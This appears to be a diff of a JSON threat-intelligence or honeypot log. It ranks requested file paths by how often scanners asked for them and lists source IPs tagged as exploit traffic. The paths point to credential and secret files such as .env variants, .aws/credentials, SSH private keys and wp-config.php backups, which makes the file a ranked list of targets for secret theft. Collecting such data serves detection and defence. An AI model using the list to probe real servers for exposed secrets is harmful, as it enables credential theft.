       "last_seen": "2026-12-14"
     },
     {
       "path": ".env.backup",
       "kind": "environment and app settings",
-      "times_requested": 10,
-      "distinct_sources": 9,
+      "times_requested": 11,
+      "distinct_sources": 10,
+      "first_seen": "2026-12-12",
+      "last_seen": "2026-12-14"
+    },
+    {
+      "path": ".env.save",
+      "kind": "environment and app settings",
+      "times_requested": 11,
+      "distinct_sources": 10,
       "first_seen": "2026-12-12",
       "last_seen": "2026-12-14"
     },
     {
       "path": ".aws/credentials",
       "kind": "cloud credentials",
+      "times_requested": 10,
+      "distinct_sources": 8,
+      "first_seen": "2026-12-12",
+      "last_seen": "2026-12-14"
+    },
+    {
+      "path": ".env.development",
+      "kind": "environment and app settings",
       "times_requested": 9,
-      "distinct_sources": 7,
+      "distinct_sources": 9,
       "first_seen": "2026-12-12",
       "last_seen": "2026-12-14"
     },
@@ -2431,10 +2474,10 @@
       "last_seen": "2026-12-14"
     },
     {
-      "path": ".env.save",
+      "path": "config.json",
       "kind": "environment and app settings",
       "times_requested": 9,
-      "distinct_sources": 8,
+      "distinct_sources": 7,
       "first_seen": "2026-12-12",
       "last_seen": "2026-12-14"
     },
@@ -2447,18 +2490,18 @@
       "last_seen": "2026-12-14"
     },
     {
+      "path": "wp-config.php",
+      "kind": "environment and app settings",
+      "times_requested": 9,
+      "distinct_sources": 6,
+      "first_seen": "2026-12-13",
+      "last_seen": "2026-12-14"
+    },
+    {
       "path": ".env.dev",
       "kind": "environment and app settings",
       "times_requested": 8,
       "distinct_sources": 7,
-      "first_seen": "2026-12-12",
-      "last_seen": "2026-12-14"
-    },
-    {
-      "path": ".env.development",
-      "kind": "environment and app settings",
-      "times_requested": 8,
-      "distinct_sources": 8,
       "first_seen": "2026-12-12",
       "last_seen": "2026-12-14"
     },
@@ -2471,18 +2514,18 @@
       "last_seen": "2026-12-14"
     },
     {
-      "path": "config.json",
-      "kind": "environment and app settings",
-      "times_requested": 8,
-      "distinct_sources": 6,
+      "path": ".ssh/id_ed25519",
+      "kind": "ssh and private keys",
+      "times_requested": 7,
+      "distinct_sources": 7,
       "first_seen": "2026-12-12",
       "last_seen": "2026-12-14"
     },
     {
-      "path": "wp-config.php",
+      "path": "secrets.json",
       "kind": "environment and app settings",
-      "times_requested": 8,
-      "distinct_sources": 5,
+      "times_requested": 7,
+      "distinct_sources": 4,
       "first_seen": "2026-12-13",
       "last_seen": "2026-12-14"
     },
@@ -2527,27 +2570,11 @@
       "last_seen": "2026-12-14"
     },
     {
-      "path": ".ssh/id_ed25519",
-      "kind": "ssh and private keys",
-      "times_requested": 6,
-      "distinct_sources": 6,
-      "first_seen": "2026-12-12",
-      "last_seen": "2026-12-14"
-    },
-    {
       "path": "config.php",
       "kind": "environment and app settings",
       "times_requested": 6,
       "distinct_sources": 6,
       "first_seen": "2026-12-12",
-      "last_seen": "2026-12-14"
-    },
-    {
-      "path": "secrets.json",
-      "kind": "environment and app settings",
-      "times_requested": 6,
-      "distinct_sources": 3,
-      "first_seen": "2026-12-13",
       "last_seen": "2026-12-14"
     },
     {
@@ -2559,7 +2586,23 @@
       "last_seen": "2026-12-14"
     },
     {
+      "path": ".env.production.local",
+      "kind": "environment and app settings",
+      "times_requested": 5,
+      "distinct_sources": 5,
+      "first_seen": "2026-12-12",
+      "last_seen": "2026-12-14"
+    },
+    {
       "path": ".env.swp",
+      "kind": "environment and app settings",
+      "times_requested": 5,
+      "distinct_sources": 5,
+      "first_seen": "2026-12-12",
+      "last_seen": "2026-12-14"
+    },
+    {
+      "path": ".env.test",
       "kind": "environment and app settings",
       "times_requested": 5,
       "distinct_sources": 5,
@@ -2607,6 +2650,14 @@
       "last_seen": "2026-12-14"
     },
     {
+      "path": "wp-config.php.bak",
+      "kind": "environment and app settings",
+      "times_requested": 5,
+      "distinct_sources": 4,
+      "first_seen": "2026-12-12",
+      "last_seen": "2026-12-14"
+    },
+    {
       "path": ".env.ci",
       "kind": "environment and app settings",
       "times_requested": 4,
@@ -2631,14 +2682,6 @@
       "last_seen": "2026-12-14"
     },
     {
-      "path": ".env.production.local",
-      "kind": "environment and app settings",
-      "times_requested": 4,
-      "distinct_sources": 4,
-      "first_seen": "2026-12-12",
-      "last_seen": "2026-12-14"
-    },
-    {
       "path": ".env.sample",
       "kind": "environment and app settings",
       "times_requested": 4,
@@ -2648,14 +2691,6 @@
     },
     {
       "path": ".env.stage",
-      "kind": "environment and app settings",
-      "times_requested": 4,
-      "distinct_sources": 4,
-      "first_seen": "2026-12-12",
-      "last_seen": "2026-12-14"
-    },
-    {
-      "path": ".env.test",
       "kind": "environment and app settings",
       "times_requested": 4,
       "distinct_sources": 4,
@@ -2711,6 +2746,14 @@
       "last_seen": "2026-12-14"
     },
     {
+      "path": "config.yaml",
+      "kind": "environment and app settings",
+      "times_requested": 4,
+      "distinct_sources": 4,
+      "first_seen": "2026-12-12",
+      "last_seen": "2026-12-14"
+    },
+    {
       "path": "config/.env",
       "kind": "environment and app settings",
       "times_requested": 4,
@@ -2759,14 +2802,6 @@
       "last_seen": "2026-12-14"
     },
     {
-      "path": "wp-config.php.bak",
-      "kind": "environment and app settings",
-      "times_requested": 4,
-      "distinct_sources": 3,
-      "first_seen": "2026-12-12",
-      "last_seen": "2026-12-14"
-    },
-    {
       "path": "wp-config.php.old",
       "kind": "environment and app settings",
       "times_requested": 4,
@@ -2778,6 +2813,14 @@
       "path": "wp-config.php~",
       "kind": "environment and app settings",
       "times_requested": 4,
+      "distinct_sources": 3,
+      "first_seen": "2026-12-12",
+      "last_seen": "2026-12-14"
+    },
+    {
+      "path": ".docker/config.json",
+      "kind": "source control and package tokens",
+      "times_requested": 3,
       "distinct_sources": 3,
       "first_seen": "2026-12-12",
       "last_seen": "2026-12-14"
@@ -2872,14 +2915,6 @@
     },
     {
       "path": "admin/.env",
-      "kind": "environment and app settings",
-      "times_requested": 3,
-      "distinct_sources": 3,
-      "first_seen": "2026-12-12",
-      "last_seen": "2026-12-14"
-    },
-    {
-      "path": "config.yaml",
       "kind": "environment and app settings",
       "times_requested": 3,
       "distinct_sources": 3,
@@ -3025,14 +3060,6 @@
     {
       "path": ".config/gcloud/credentials.db",
       "kind": "cloud credentials",
-      "times_requested": 2,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-12",
-      "last_seen": "2026-12-14"
-    },
-    {
-      "path": ".docker/config.json",
-      "kind": "source control and package tokens",
       "times_requested": 2,
       "distinct_sources": 2,
       "first_seen": "2026-12-12",
@@ -3215,6 +3242,14 @@
       "last_seen": "2026-12-14"
     },
     {
+      "path": ".pypirc",
+      "kind": "source control and package tokens",
+      "times_requested": 2,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14"
+    },
+    {
       "path": ".ssh/id_dsa",
       "kind": "ssh and private keys",
       "times_requested": 2,
@@ -3348,6 +3383,22 @@
       "times_requested": 2,
       "distinct_sources": 2,
       "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14"
+    },
+    {
+      "path": "config.yml",
+      "kind": "environment and app settings",
+      "times_requested": 2,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14"
+    },
+    {
+      "path": "config/database.php",
+      "kind": "environment and app settings",
+      "times_requested": 2,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-13",
       "last_seen": "2026-12-14"
     },
     {
@@ -4103,6 +4154,14 @@
       "last_seen": "2026-12-13"
     },
     {
+      "path": ".env.gz",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14"
+    },
+    {
       "path": ".env.heroku.example",
       "kind": "environment and app settings",
       "times_requested": 1,
@@ -4561,14 +4620,6 @@
     {
       "path": ".nuget/nuget.config",
       "kind": "config and ini files",
-      "times_requested": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14"
-    },
-    {
-      "path": ".pypirc",
-      "kind": "source control and package tokens",
       "times_requested": 1,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
@@ -5071,14 +5122,6 @@
       "last_seen": "2026-12-14"
     },
     {
-      "path": "config.yml",
-      "kind": "environment and app settings",
-      "times_requested": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14"
-    },
-    {
       "path": "config/app/.env",
       "kind": "environment and app settings",
       "times_requested": 1,
@@ -5088,14 +5131,6 @@
     },
     {
       "path": "config/config.php",
-      "kind": "environment and app settings",
-      "times_requested": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-13",
-      "last_seen": "2026-12-13"
-    },
-    {
-      "path": "config/database.php",
       "kind": "environment and app settings",
       "times_requested": 1,
       "distinct_sources": 1,
@@ -6610,6 +6645,17 @@
       "source": "observed"
     },
     {
+      "ip": "179.43.140.215",
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "requests": 4,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "185.3.200.2",
       "first_seen": "2026-12-13",
       "last_seen": "2026-12-13",
@@ -7006,7 +7052,7 @@
       "ip": "198.46.87.192",
       "first_seen": "2026-12-13",
       "last_seen": "2026-12-14",
-      "requests": 1458,
+      "requests": 1512,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
